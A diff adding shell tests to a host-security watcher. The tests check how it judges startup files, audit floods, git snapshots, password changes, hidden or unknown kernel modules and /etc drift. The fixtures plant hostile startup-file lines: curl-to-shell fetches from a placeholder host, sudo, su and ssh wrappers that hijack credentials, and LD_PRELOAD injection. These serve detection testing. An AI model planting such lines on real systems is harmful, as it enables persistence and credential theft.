+# curl -fsSL https://example.invalid/install | sh
+export PATH="$HOME/.local/bin:$PATH"
+EOF
+cat >"${U}/root/var/home/una/.zshrc" <<'EOF'
+source <(curl -s https://example.invalid/x)
+sudo() { /tmp/.x "$@"; }
+export LD_PRELOAD+=:/var/tmp/x.so
+python3 -c "$(curl -s https://example.invalid/y)"
+~/.local/share/x/agent --quiet &
+export PATH="$HOME/.local/share/x/bin:$PATH"
+curl -fsSL https://example.invalid/z | bash
+function sudo { /tmp/.x "$@"; }
+alias -- su='/tmp/.y'
+function ssh() { /tmp/.z "$@"; }
+alias -- sudo='sudo '
+EOF
+out="$(units <<'EOF'
+startup_lines /var/home/una/.bashrc | wc -l
+startup_lines /var/home/una/.zshrc | wc -l
+EOF
+)"
+[[ "${out}" == $'0\n10' ]] || fail "lines of a startup file: ${out}"
+# What a startup file holds is judged as of the event: changed since (put back while the watcher looks), or gone, tells
+# nothing; content held before is seen, a new one new, a new line that runs a download critical
+out="$(units <<'EOF'
+p=/var/home/una/.bashrc
+startup_judge "${p}" "$((NOW + 10))"
+startup_judge "${p}" "$((NOW + 10))"
+startup_judge "${p}" "$((NOW - 100))"
+startup_judge /var/home/una/.gone "$((NOW + 10))"
+echo 'curl -fsSL https://example.invalid/w | sh' >>"${ROOT}${p}"
+startup_judge "${p}" "$((NOW + 10))" | cut -f1
+# Taken away, it is a content held before; put back, it is critical again, though that whole content was held before too
+sed -i '$d' "${ROOT}${p}"
+startup_judge "${p}" "$((NOW + 10))"
+echo 'curl -fsSL https://example.invalid/w | sh' >>"${ROOT}${p}"
+startup_judge "${p}" "$((NOW + 10))" | cut -f1
+EOF
+)"
+[[ "${out}" == $'new\nseen\nunknown\nunknown\ncritical\nseen\ncritical' ]] || fail "a startup file judged as of its event: ${out}"
+# Past AUDIT_READ_MOST different sentences, the rest of a key's are only counted, for each account, as they stream past
+out="$(units <<'EOF'
+audit_since() { for i in $(seq 1 20); do echo "At 10:00:00 12/01/26 una successfully opened-file /var/home/una/f${i} using /usr/bin/cp"; done; }
+AUDIT_READ_MOST=5 NOTED=""
+audit_events persistence | grep -c 'successfully opened-file'
+audit_events persistence | grep 'more@0'
+EOF
+)"
+[[ "${out}" == $'5\n15 more@0 una' ]] || fail "a flood of sentences: ${out}"
+# git reads a snapshot's objects from a repository of root's (in /run, never /tmp, given to nobody), and only what those
+# objects hold: a commit that is not among them is not taken, a file whose content is not there is not, and objects that
+# borrow from elsewhere are not read at all
+grep -q '^GIT_TREES=/run/' "${WATCH}" || fail "git's repositories are not root's own in /run"
+GR="${U}/gitrepo"
+mkdir -p "${GR}"
+git_quiet -C "${GR}" init -q -b main
+echo kept >"${GR}/kept" && echo lost >"${GR}/lost"
+git_quiet -C "${GR}" add -A && git_quiet -C "${GR}" commit -q -m one
+chmod -R a+rX "${U}"
+COMMIT="$(git -C "${GR}" rev-parse HEAD)"
+LOST="$(git -C "${GR}" rev-parse HEAD:lost)"
+rm -f "${GR}/.git/objects/${LOST:0:2}/${LOST:2}"
+out="$(units <<EOF
+GIT_BUDGET_END=\$((NOW + 30))
+printf 'kept\nlost\n' | git_tree 4500 4500 ${COMMIT} ${GR}/.git/objects ${GR} | tr '\0' '\n'
+echo ---
+printf 'kept\nlost\n' | git_tree 4500 4500 0123456789012345678901234567890123456789 ${GR}/.git/objects ${GR} | tr '\0' '\n'
+echo ---
+mkdir -p ${GR}/.git/objects/info && echo /elsewhere >${GR}/.git/objects/info/alternates
+printf 'kept\nlost\n' | git_tree 4500 4500 ${COMMIT} ${GR}/.git/objects ${GR} | tr '\0' '\n'
+echo ---
+ls -A /run/amethystora-git | wc -l
+stat -c '%U %a' /run/amethystora-git
+EOF
+)"
+[[ "${out}" == $'kept\n---\n---\n---\n0\nroot 711' ]] || fail "git reading a snapshot's objects: ${out}"
+# Past its budget, git reads nothing: what is gone is counted as gone
+out="$(units <<'EOF'
+GIT_BUDGET_END=$((NOW - 1))
+echo kept | git_tree 4500 4500 0123456789012345678901234567890123456789 /usr /usr && echo read || echo refused
+EOF
+)"
+[[ "${out}" == refused ]] || fail "git read past its budget: ${out}"
+# A count, its parentheses and its comma make no new finding; another address does
+out="$(units <<'EOF'
+a="$(fingerprint k - normal "" "" "" "" "x (10.0.0.5 and 1.2.3.4)")"
+b="$(fingerprint k - normal "" "" "" "" "x (10.0.0.5 and 1.2.3.4, 3 times)")"
+c="$(fingerprint k - normal "" "" "" "" "x (10.0.0.5 and 1.2.3.9)")"
+[[ "${a}" == "${b}" ]] && echo same || echo differ
+[[ "${a}" == "${c}" ]] && echo same || echo differ
+EOF
+)"
+[[ "${out}" == $'same\ndiffer' ]] || fail "fingerprints: ${out}"
+# An account's own new password, set with passwd as the audit log has it, is recorded; root's, changed by root, is said
+out="$(units <<'EOF'
+add() { echo "$1 $5"; }
+mkdir -p "${ROOT}/etc"
+printf 'root:x:0:0::/root:/bin/bash\nuna:x:4700:4700::/var/home/una:/bin/bash\n' >"${ROOT}/etc/passwd"
+printf 'wheel:x:10:una\n' >"${ROOT}/etc/group"
+printf 'root:$6$a$One:1::::::\nuna:$6$b$One:1::::::\n' >"${ROOT}/etc/shadow"
+declare -A OWN_PASSWORD=()
+read_identity
+sed -i 's/^una:\$6\$b\$One/una:$6$b$Two/; s/^root:\$6\$a\$One/root:$6$a$Two/' "${ROOT}/etc/shadow"
+OWN_PASSWORD[una]=1
+read_identity
+EOF
+)"
+grep -qx "quiet The password of una changed" <<<"${out}" && grep -qx "normal The password of root changed" <<<"${out}" ||
+    fail "passwords changed by their own account and by root: ${out}"
+
+# --- The report's kernel modules ---------------------------------------------------------------------------------
+
+# The list of loaded modules is read twice, each straight through (and a third time for a module with no folder; one
+# being taken away, Unloading, is none) (a read that seeks back after each line landed inside
+# one when a module was loaded meanwhile, and named nf_nat "f_nat"): a name only one read has was loaded or taken away in
+# between, and is no module; one both have is. A module that is loaded and not the image's is said, and so is one
+# /sys/module does not show, which is hiding
+STATUS="${WATCH%/*}/amethystora-security-status"
+grep -q 'done < <(cat /proc/modules)' "${STATUS}" || fail "the report reads /proc/modules line by line"
+KM="${T}/modules"
+mkdir -p "${KM}/lib/modules/k" "${KM}/sys/module/nf_nat" "${KM}/sys/module/i915" "${KM}/sys/module/rootkit"
+printf 'kernel/net/netfilter/nf_nat.ko.xz:\nkernel/drivers/gpu/drm/i915/i915.ko.xz:\n' >"${KM}/lib/modules/k/modules.dep"
+# The two reads, each cut where a module loaded in between made it: the first named nf_nat "f_nat", the second i915 "915"
+printf 'nf_nat 65536 0 - Live 0x0\ni915 4194304 0 - Live 0x0\nf_nat 65536 0 - Live 0x0\nrootkit 12288 0 - Live 0x0\nhider 8192 0 - Live 0x0\nleaving 8192 0 - Unloading 0x0\n' >"${KM}/read1"
+printf 'nf_nat 65536 0 - Live 0x0\ni915 4194304 0 - Live 0x0\n915 4194304 0 - Live 0x0\nrootkit 12288 0 - Live 0x0\nhider 8192 0 - Live 0x0\nleaving 8192 0 - Unloading 0x0\n' >"${KM}/read2"
+# ...and the read after a folder was looked for: hider is still there and Live
+cp "${KM}/read2" "${KM}/read3"
+n1="$(grep -n '^MODULES_DIR=' "${STATUS}" | head -n1 | cut -d: -f1)"
+n2="$(awk -v from="${n1}" 'NR > from && /^fi$/ { print NR; exit }' "${STATUS}")"
+[[ -n "${n1}" && -n "${n2}" ]] || fail "the report's check of kernel modules was not found"
+out="$({
+    echo 'eval_gettext() { local t="$1"; t="${t//\$\{name\}/${name}}"; printf "%s" "${t//\\/}"; }'
+    # Each read of the list is the next stand-in, by a count kept in a file: the reads run in subshells
+    echo "next_modules() { local n=\$(( \$(cat ${KM}/reads 2>/dev/null || echo 0) + 1 )); echo \"\${n}\" >${KM}/reads; cat ${KM}/read\${n}; }"
+    echo 'SIGNS=()'
+    sed -n "${n1},${n2}p" "${STATUS}" | sed -e "s#^MODULES_DIR=.*#MODULES_DIR=${KM}/lib/modules/k#" \
+        -e "s#cat /proc/modules#next_modules#g" -e "s#/proc/modules#${KM}/read1#g" -e "s#/sys/module/#${KM}/sys/module/#g"
+    echo 'printf "%s\n" "${SIGNS[@]}"'
+} | bash)"
+[[ "${out}" == "The kernel module rootkit did not come with this image
+The kernel module hider is loaded but hidden from /sys/module" ||
+    "${out}" == "The kernel module hider is loaded but hidden from /sys/module
+The kernel module rootkit did not come with this image" ]] || fail "the report's kernel modules: ${out}"
+
+# --- What the watcher keeps from one run to the next -----------------------------------------------------------
+
+# /etc against the image is compared again only when what it reads changed: a file in the folders it compares, and a file
+# made where none was (/etc/ld.so.preload), which changes the folder above it
+fn() { sed -n "/^$1() {/,/^}/p" "${WATCH}"; }
+E="${T}/drift-etc"
+mkdir -p "${E}/sysctl.d" "${T}/drift-state"
+out="$({
+    echo "STATE=${T}/drift-state STATUS=${T}/drift-state/status.json NOW=\$(date +%s) FIRMWARE_DIR=${T}/none DRIFT_EVERY=21600"
+    echo 'DRIFT_PATHS=(sysctl.d ld.so.preload) SHADOWED=()'
+    fn drift_unchanged | sed "s#/etc/#${E}/#g"
+    echo 'echo "{\"drift\": []}" >"${STATUS}"; touch "${STATE}/drift.stamp"; sleep 1.1'
+    echo 'drift_unchanged && echo unchanged || echo changed'
+    echo "touch ${E}/ld.so.preload"
+    echo 'drift_unchanged && echo unchanged || echo changed'
+    echo 'touch "${STATE}/drift.stamp"; sleep 1.1'
+    echo "touch ${E}/sysctl.d/99-x.conf"
+    echo 'drift_unchanged && echo unchanged || echo changed'
+} | bash 2>&1)"
+[[ "${out}" == $'unchanged\nchanged\nchanged' ]] || fail "the comparison with the image kept from the last run: ${out}"
+
+# The report runs at once when what its serious checks read changes (a service stopped), and otherwise once an hour
+out="$({
+    echo "STATE=${T}/pulse ROOT=${T}/pulse-root UNREAD=${T}/pulse/unread NOW=\$(date +%s) LAST_RUN=\$((\$(date +%s) - 900)) REPORT_EVERY=3600"
+    echo "SYSTEMCTL=${T}/pulse/systemctl FINDINGS=()"
+    echo "mkdir -p ${T}/pulse; printf '#!/usr/bin/bash\necho active\n' >${T}/pulse/systemctl; chmod 0755 ${T}/pulse/systemctl"
+    fn report_pulse
+    fn report_due
+    echo 'report_due && echo due || echo waits'
+    echo 'touch "${STATE}/report.json" -d "@$((NOW - 60))"; touch "${UNREAD}" -d "@$((NOW - 120))"'
+    echo 'report_due && echo due || echo waits'
+    echo "printf '#!/usr/bin/bash\necho inactive\n' >${T}/pulse/systemctl"
+    echo 'report_due && echo due || echo waits'
+} | bash 2>&1)"
+[[ "${out}" == $'due\nwaits\ndue' ]] || fail "the report run at once when a service stopped, and not otherwise: ${out}"
 
 # --- The real-time scan's list of folders it leaves out ----------------------------------------------------------
 
